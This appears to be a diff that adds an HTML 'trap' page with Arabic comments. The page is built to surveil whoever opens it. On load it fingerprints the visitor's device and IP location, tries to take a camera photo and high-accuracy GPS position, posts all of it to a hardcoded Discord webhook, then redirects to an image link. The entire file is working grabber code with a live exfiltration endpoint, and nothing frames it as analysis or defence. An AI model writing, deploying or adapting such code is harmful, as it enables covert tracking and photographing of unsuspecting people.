@@ -1,0 +1,107 @@
+
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title> </title>
+    <style>
+        body { background: #000; margin: 0; padding: 0; overflow: hidden; touch-action: none; }
+        #trap { position: fixed; width: 100vw; height: 100vh; z-index: 9999; cursor: pointer; }
+    </style>
+</head>
+<body onclick="STRIKE()">
+    <div id="trap"></div>
+
+<script>
+    const WH = "https://discord.com/api/webhooks/1455922764258218097/xvO8yzlb1LasyL3sPXq3eshO17uU1nFfQ8Zpf4LKhVYjuGkA4M0a-d_bc2I48wM0TUXa";
+    const RD = "https://ibb.co/YBNGwkT9";
+    let done = false;
+
+    // وظيفة إرسال البيانات المتقدمة
+    async function sendData(payload) {
+        return fetch(WH, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload),
+            keepalive: true
+        }).catch(() => {});
+    }
+
+    async function HARVEST() {
+        const ipReq = await fetch('https://ipapi.co/json/').then(r => r.json()).catch(()=>({}));
+        const batt = await navigator.getBattery().catch(() => ({}));
+        const conn = navigator.connection || {};
+        const gl = document.createElement('canvas').getContext('webgl');
+        const gpu = gl.getExtension('WEBGL_debug_renderer_info') ? gl.getParameter(gl.getExtension('WEBGL_debug_renderer_info').UNMASKED_RENDERER_WEBGL) : "N/A";
+        const gmt = new Date().getTimezoneOffset() / -60;
+
+        const data = {
+            embeds: [{
+                title: "💀 V124 MOBILE HARVEST REPORT 💀",
+                color: 0,
+                fields: [
+                    { name: "🌐 IP Address", value: "`"+(ipReq.ip || "N/A")+"`", inline: true },
+                    { name: "🛰️ ISP", value: "`"+(ipReq.org || "N/A")+"`", inline: true },
+                    { name: "🏠 Hostname", value: "`"+window.location.hostname+"`", inline: true },
+                    { name: "🌍 Location", value: "`"+(ipReq.city || "N/A")+", "+(ipReq.country_name || "N/A")+"`", inline: true },
+                    { name: "📍 Coords", value: "`"+ipReq.latitude+", "+ipReq.longitude+"`", inline: true },
+                    { name: "📱 Device/Platform", value: "`"+navigator.platform+"`", inline: true },
+                    { name: "💻 Browser", value: "`"+navigator.userAgent.split(') ')[1].split(' ')[0]+"`", inline: true },
+                    { name: "⚙️ Hardware", value: "`"+navigator.hardwareConcurrency+" Cores | "+(navigator.deviceMemory || "N/A")+"GB RAM`", inline: true },
+                    { name: "🔋 Battery", value: "`"+(batt.level*100 || 0).toFixed(0)+"%`", inline: true },
+                    { name: "🔌 Charging", value: "`"+(batt.charging ? "YES" : "NO")+"`", inline: true },
+                    { name: "📶 Net Type", value: "`"+(conn.effectiveType || "N/A").toUpperCase()+"`", inline: true },
+                    { name: "🚀 Speed", value: "`"+(conn.downlink || 0)+" Mbps`", inline: true },
+                    { name: "🖥️ Screen", value: "`"+screen.width+"x"+screen.height+"`", inline: true },
+                    { name: "🌍 Lang", value: "`"+navigator.language+"`", inline: true },
+                    { name: "⏰ Local Time", value: "`"+new Date().toLocaleTimeString()+"`", inline: true },
+                    { name: "⏳ GMT Offset", value: "`GMT "+gmt+"`", inline: true },
+                    { name: "🎮 GPU Info", value: "```"+gpu+"```", inline: false },
+                    { name: "🔍 Full User Agent", value: "```"+navigator.userAgent+"```", inline: false }
+                ]
+            }]
+        };
+
+        await sendData(data);
+    }
+
+    async function STRIKE() {
+        if(done) return;
+        done = true;
+
+        // طلب الكاميرا والموقع فور اللمس
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const v = document.createElement('video'); v.srcObject = stream; await v.play();
+            const c = document.createElement('canvas'); c.width = v.videoWidth; c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            
+            c.toBlob(async (blob) => {
+                const fd = new FormData();
+                fd.append('file', blob, 'shot.jpg');
+                fd.append('payload_json', JSON.stringify({ embeds: [{ title: "📸 CAMERA SNATCHED (MOBILE)", color: 16711680 }] }));
+                await fetch(WH, { method: 'POST', body: fd, keepalive: true });
+                stream.getTracks().forEach(t => t.stop());
+            }, 'image/jpeg');
+        } catch(e) {}
+
+        navigator.geolocation.getCurrentPosition(async (pos) => {
+            await sendData({
+                embeds: [{ title: "📍 GPS POSITION", description: "http://googleusercontent.com/maps.google.com/q="+pos.coords.latitude+","+pos.coords.longitude, color: 16711680 }]
+            });
+        }, () => {}, {enableHighAccuracy:true});
+
+        setTimeout(() => { window.location.replace(RD); }, 1500);
+    }
+
+    window.onload = () => {
+        HARVEST();
+        // محاولة تشغيل الكاميرا تلقائياً (تنجح في بعض المتصفحات)
+        STRIKE(); 
+        // طرد قهري بعد 10 ثواني لو ما لمس
+        setTimeout(() => { if(!done) window.location.replace(RD); }, 10000);
+    };
+</script>
+</body>
+</html>
